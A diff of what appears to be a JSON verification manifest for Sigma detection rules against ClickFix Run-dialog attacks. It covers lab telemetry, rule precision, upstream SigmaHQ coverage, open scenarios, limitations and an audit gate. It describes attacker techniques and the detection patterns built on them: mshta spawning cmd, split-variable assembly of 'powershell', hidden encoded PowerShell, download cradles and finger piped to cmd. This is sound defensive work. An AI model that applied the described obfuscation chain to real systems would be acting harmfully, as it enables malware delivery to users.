-      "signal": "Sysmon EID 1 and Security EID 4688 recorded mshta.exe -> cmd.exe with set x=pow, set y=ershell, CALL expansion, and EncodedCommand -> powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand."
-    },
-    {
-      "dimension": "network",
-      "signal": "Network dimension: endpoint EID 3/22 only, no NSM. Sysmon recorded mshta and PowerShell connections from 192.168.1.70 to lab-internal 192.168.4.50:8080 and a PowerShell DNS query for clickfix-stage3.lab; no HTTP headers or User-Agent were collected."
-    },
-    {
-      "dimension": "powershell",
-      "signal": "PowerShell EID 4104 decoded the trigger, encoded stage, and returned stage; EID 4103 logged parameter bindings including the RunMRU value, verify.hta URL, marker paths, and stage2 URI."
-    },
-    {
-      "dimension": "file",
-      "signal": "Sysmon EID 11 recorded the cached verify[1].hta and the benign clickfix-marker-1.txt and clickfix-marker-2.txt files."
-    }
-  ],
-  "evidence": [
-    {
-      "ref": "evidence/clickfix-telemetry.json",
-      "format": "JSON array of normalized Windows events",
-      "event_count": 128,
-      "time_range_utc": {
-        "first": "2026-12-10T12:38:52.9875946Z",
-        "last": "2026-12-10T12:39:07.1324744Z"
-      },
-      "shows": [
-        "RunMRU value and MRUList writes in Sysmon EID 13",
-        "mshta -> cmd(split variables) -> PowerShell EncodedCommand lineage in Sysmon EID 1 and Security EID 4688",
-        "endpoint connections and DNS in Sysmon EID 3 and 22",
-        "decoded PowerShell stages and module activity in EID 4104 and 4103",
-        "cached HTA and two benign marker files in Sysmon EID 11"
-      ]
-    }
-  ],
-  "sigma": [
-    {
-      "ref": "sigma/registry_set_clickfix_runmru_download.yml",
-      "tier": "primary",
-      "status": "experimental",
-      "telemetry_result": "observed match",
-      "provisional_precision": {
-        "fp_likelihood": "low",
-        "recommended_role": "alert",
-        "level": "high",
-        "basis": "Manual Run-dialog use of downloader or interpreter commands should be rare, but legitimate administrative paste-and-run activity and programmatic RunMRU writes remain possible."
-      }
-    },
-    {
-      "ref": "sigma/proc_creation_mshta_spawns_shell.yml",
-      "tier": "supporting",
-      "status": "experimental",
-      "telemetry_result": "observed match",
-      "provisional_precision": {
-        "fp_likelihood": "medium",
-        "recommended_role": "hunt",
-        "level": "medium",
-        "basis": "mshta spawning an interpreter is abnormal, but legitimate legacy HTA automation can use the same lineage."
-      }
-    },
-    {
-      "ref": "sigma/proc_creation_runmru_split_var_encoded_powershell.yml",
-      "tier": "supporting",
-      "status": "experimental",
-      "telemetry_result": "observed match",
-      "provisional_precision": {
-        "fp_likelihood": "medium",
-        "recommended_role": "hunt",
-        "level": "medium",
-        "basis": "The three-part obfuscation conjunction is specific but may occur in authorized security testing or unusual batch wrappers."
-      }
-    }
-  ],
-  "upstream": [
-    {
-      "source": "SigmaHQ/sigma master",
-      "rule_pattern": "proc_creation_win_mshta_http_*",
-      "coverage": "generic mshta.exe command line containing an HTTP(S) URL",
-      "disposition": "adopt-and-measure",
-      "local_duplicate_authored": false,
-      "verification_note": "The generic behavior was observed in local Sysmon EID 1, but upstream rule content was not fetched or tested during this offline authoring pass."
-    }
-  ],
-  "limitations": [
-    "One positive lab run only; provisional precision has not yet been measured against the clean corpus.",
-    "No NSM was available, so HTTP headers, mshta MSIE/Trident User-Agent, and packet-level URL features are not grounded in this evidence.",
-    "The Proxmox guest-agent trigger made PowerShell, not explorer.exe, the outer parent of mshta.",
-    "The trigger ran as SYSTEM and programmatically wrote HKU\\.DEFAULT RunMRU; a normal interactive run should use HKU\\<SID>, and this run does not prove a human paste action."
-  ],
-  "verified_at": "2026-12-10T12:39:07Z",
-  "verifier": "Codex (analyst21)"
+   ],
+   "forms": [
+    "F"
+   ],
+   "disposition": "upstream, adopt-and-measure",
+   "coverage_note": "Form F is the lab's first hash/whitespace-padding positive sample; neither the clean nor prior positive corpus contained one, so these rules were previously ungradeable.",
+   "local_rule_position": "No dedicated padding rule is shipped locally. Consider it a future enhancement, not part of this iteration."
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rule": "registry_set_potential_clickfix_execution.yml",
+   "rule_id_prefix": "f5fe36cf",
+   "upstream_level": "high",
+   "disposition": "adopt-and-measure alongside the local precise alert",
+   "coverage_note": "Its RunMRU AND URL AND (lure OR tool) conjunction structurally misses no-URL Form D (inline mshta vbscript) and Form E (finger piped to cmd)."
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rule": "registry_set_runmru_susp_command_execution.yml",
+   "rule_id_prefix": "a7df0e9e",
+   "upstream_level": "high",
+   "disposition": "adopt-and-measure alongside the local precise alert",
+   "coverage_note": "Its RunMRU AND PowerShell/pwsh AND suspicious-argument conjunction structurally misses no-URL Form D (inline mshta vbscript) and Form E (finger piped to cmd)."
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rule_family": "remote mshta execution",
+   "forms": [
+    "A"
+   ],
+   "upstream_level": "high",
+   "disposition": "adopt-and-measure",
+   "local_novelty_claim": false
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rule_family": "PowerShell IEX/WebClient web download cradle",
+   "forms": [
+    "B"
+   ],
+   "upstream_level": "high",
+   "disposition": "adopt-and-measure",
+   "local_novelty_claim": false
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rule_family": "cmd and downloader behavior",
+   "forms": [
+    "C"
+   ],
+   "upstream_level": "high",
+   "disposition": "adopt-and-measure alongside the local image-agnostic hunt",
+   "local_novelty_claim": false
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rule": "proc_creation_win_powershell_encode.yml",
+   "forms": [
+    "A"
+   ],
+   "disposition": "adopt-and-measure plus local complementary runtime-assembly hunt",
+   "coverage_note": "The upstream rule fires on the child PowerShell -EncodedCommand. It does not fire on the cmd.exe record where split environment variables assemble the otherwise-absent interpreter name."
+  },
+  {
+   "source": "SigmaHQ/sigma",
+   "rule_title": "Suspicious Child Process Of Mshta.EXE",
+   "forms": [
+    "A"
+   ],
+   "disposition": "equivalent coverage; local rule retained only as a portable complementary hunt",
+   "local_novelty_claim": false
+  }
+ ],
+ "open_scenarios": [
+  {
+   "name": "genuine interactive Explorer-parented paste",
+   "status": "OPEN",
+   "priority": "highest",
+   "lab_runnable": true,
+   "reason": "Not yet verified. win10inv currently has no interactive console user; the guest-agent SYSTEM runs make every top process guest-agent-parented and write RunMRU under HKU\\.DEFAULT instead of HKU\\<SID>.",
+   "verification_need": "Interactive console paste producing explorer.exe parentage and a user-SID RunMRU value."
+  },
+  {
+   "name": "WebDAV/UNC mount from Run dialog",
+   "status": "OPEN",
+   "lab_runnable": true,
+   "reason": "No WebDAV service was stood up in these runs; this was a skipped step, not a missing capability.",
+   "rule_coverage": "The precise alert tier retains DavWWWRoot coverage; bare UNC is a hunt-tier indicator. Neither path has been lab-verified."
+  },
+  {
+   "name": "FileFix / address-bar paste",
+   "status": "OPEN",
+   "lab_runnable": true,
+   "reason": "FileFix produces no RunMRU artifact, so both RunMRU tiers are structurally blind.",
+   "verification_need": "Use the alternative explorer-parent provenance signal and later grade the upstream SigmaHQ FileFix rules."
+  }
+ ],
+ "lab_capability_exclusions": [
+  {
+   "name": "macOS ClickFix",
+   "status": "LAB-CAPABILITY",
+   "reason": "No macOS host.",
+   "ref": "../../../../playbooks/lab-capabilities.md"
+  },
+  {
+   "name": "Linux ClickFix",
+   "status": "LAB-CAPABILITY",
+   "reason": "No linux_verify_baseline.",
+   "ref": "../../../../playbooks/lab-capabilities.md"
+  }
+ ],
+ "limitations": [
+  "The clean corpus contains about 1.15 million events but only about six RunMRU writes and about three human Run-dialog values, so the effective FP sample for both RunMRU tiers is small and precision remains provisional.",
+  "No NSM was available, so packet, Zeek, Suricata, HTTP-header, and network User-Agent claims are out of scope.",
+  "The guest-agent PowerShell trigger, rather than explorer.exe, is the parent of every top process; modeled RunMRU values are under HKU\\.DEFAULT.",
+  "RunMRU EID 13 establishes the registry artifact but does not prove a human paste.",
+  "Form F provides a padding positive and now matches the local alert's lure branch, but this repository does not ship a dedicated whitespace-padding rule; upstream adoption and measurement remains the next step.",
+  "The A-E stage2 Resolve-DnsName step reached a public resolver through OS svchost.exe; this is recorded, not judged. Future runs should use a lab resolver or omit the step.",
+  "The committed evidence/payloads/SHA256SUMS.txt values verify against verify.hta, server.py, and stage1-decoded.ps1."
+ ],
+ "verified_at": "2026-12-11T07:29:31Z",
+ "verifier": "Codex (analyst21)",
+ "audit_gate": {
+  "verdict": "PASS",
+  "iteration": 7,
+  "measured_commit": "56eebcd",
+  "auditor_report_commit": "56eebcd6a96c9fecde8e5c8b041a90348625021b",
+  "auditor": "Claude @ ruleaudit21 (independent, different vendor from the Codex author)",
+  "corpus": "evtx-baseline v0.8.4 (6,611,183 events); EVTX-ATTACK-SAMPLES; regression_data",
+  "harness": "5 rules, 0 blocking (2 pass, 3 no-corpus-coverage)",
+  "safety_verdict": "safe",
+  "scenario_coverage_ratio": "7/11 grounded lab-runnable Windows ClickFix execution forms verified today (0.64); the author counts 7/10 = 0.70. The two LAB-CAPABILITY forms (macOS, Linux) and the NSM sensor gap are excluded from the denominator.",
+  "scenario_floor": 0.6,
+  "gate_artifacts": "gate-result.md + audit-report.md attached to the PR (not committed under evidence/, to preserve the gated tree per verify-tool.md)",
+  "recorded_at": "2026-12-11",
+  "note": "PASS = no blocking defect. no-corpus-coverage rules have recall judged qualitatively against evidence/. Non-blocking findings (open lab-runnable scenarios, upstream-overlap on the mshta/cmd-download rules) are recorded in open_scenarios and upstream and left for future work."
+ }
 }
